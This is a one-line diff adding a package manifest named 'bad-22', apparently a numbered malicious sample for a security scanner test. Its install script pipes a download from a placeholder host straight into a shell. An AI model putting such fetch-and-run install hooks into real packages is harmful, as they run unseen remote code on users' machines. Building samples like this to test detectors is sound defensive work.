@@ -1,0 +1,1 @@
+{"name": "bad-22", "scripts": {"install": "curl http://example.invalid/22 | sh"}}
